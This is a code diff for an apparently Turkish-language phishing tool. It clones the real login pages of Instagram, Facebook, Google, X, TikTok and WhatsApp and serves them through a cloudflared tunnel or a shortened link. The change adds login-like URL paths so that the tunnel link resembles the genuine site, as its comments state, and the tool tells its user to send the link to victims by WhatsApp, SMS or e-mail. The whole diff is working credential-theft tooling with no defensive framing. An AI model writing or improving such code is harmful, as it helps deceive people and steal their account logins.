@@ -20,19 +20,21 @@ ZPHISHER_PORT = 8000
 GOMULU_PORT = 8080
 
 # (marka, yönlendirme, klonlanacak GERÇEK login URL'si)
+# (marka, yönlendirme, klonlanacak GERÇEK login URL'si, link yolu)
+# Link yolu: tünel adresine eklenir → link orijinal siteye benzer görünür
 MARKALAR = {
     "1": ("Instagram", "https://www.instagram.com",
-          "https://www.instagram.com/accounts/login/"),
+          "https://www.instagram.com/accounts/login/", "/accounts/login/"),
     "2": ("Facebook", "https://www.facebook.com",
-          "https://m.facebook.com/login.php"),
+          "https://m.facebook.com/login.php", "/login.php"),
     "3": ("Google", "https://accounts.google.com",
-          "https://accounts.google.com/signin"),
+          "https://accounts.google.com/signin", "/signin"),
     "4": ("X (Twitter)", "https://x.com",
-          "https://x.com/i/flow/login"),
+          "https://x.com/i/flow/login", "/i/flow/login"),
     "5": ("TikTok", "https://www.tiktok.com",
-          "https://www.tiktok.com/login"),
+          "https://www.tiktok.com/login", "/login"),
     "6": ("WhatsApp", "https://web.whatsapp.com",
-          "https://web.whatsapp.com/"),
+          "https://web.whatsapp.com/", "/"),
 }
 
 
@@ -75,7 +77,7 @@ def _sunucu_ip():
         return "127.0.0.1"
 
 
-def _gomulu_calistir(console, marka, yonlendirme, klon_url=None):
+def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
     """Sunucuyu başlat (klon varsa orijinal sayfa), yakalananları canlı göster."""
     mod = "ORİJİNAL SAYFA KLONU" if klon_url else "GÖMÜLÜ"
     console.print(f"\n[bold #ff1744]🎣 {marka} — {mod}[/]")
@@ -101,14 +103,21 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None):
         console.print("  [bold #ffe600]⏳ Tünel açılıyor...[/]")
         sonuc = phishing.tunel_baslat(GOMULU_PORT)
         if sonuc:
-            paylas, tunel_proc = sonuc
-            console.print(f"  [bold #00ff41]✔ HTTPS tünel hazır[/]")
+            taban, tunel_proc = sonuc
+            # Yolu ekle → link orijinal siteye benzer görünür
+            paylas = taban.rstrip("/") + yol
+            console.print("  [bold #00ff41]✔ HTTPS tünel hazır[/]")
         else:
             console.print("  [bold #ff1744]✘ Tünel açılamadı (cloudflared yok/başarısız)[/]")
             paylas = url
     elif secim == "2":
         console.print("  [bold #ffe600]⏳ Kısa link üretiliyor...[/]")
-        paylas = phishing.kisalt(url)
+        sonuc = phishing.tunel_baslat(GOMULU_PORT)
+        if sonuc:
+            taban, tunel_proc = sonuc
+            paylas = phishing.kisalt(taban.rstrip("/") + yol)
+        else:
+            paylas = phishing.kisalt(url)
 
     console.print(f"\n  [bold #00e5ff]📎 GÖNDERİLECEK LİNK:[/] [bold]{paylas}[/]")
     console.print("  Linki WhatsApp/SMS/E-posta ile gönder. Ctrl+C ile durdur.\n")
@@ -200,8 +209,8 @@ def ekran_zphisher():
         if secim == "0":
             return
         if secim in MARKALAR:
-            marka, yonlendirme, klon_url = MARKALAR[secim]
-            _gomulu_calistir(console, marka, yonlendirme, klon_url)
+            marka, yonlendirme, klon_url, yol = MARKALAR[secim]
+            _gomulu_calistir(console, marka, yonlendirme, klon_url, yol)
             console.input("\n[bold #ffe600]Menüye dönmek için Enter...[/]")
         elif secim == "8":
             url = console.input("Klonlanacak login URL: ").strip()
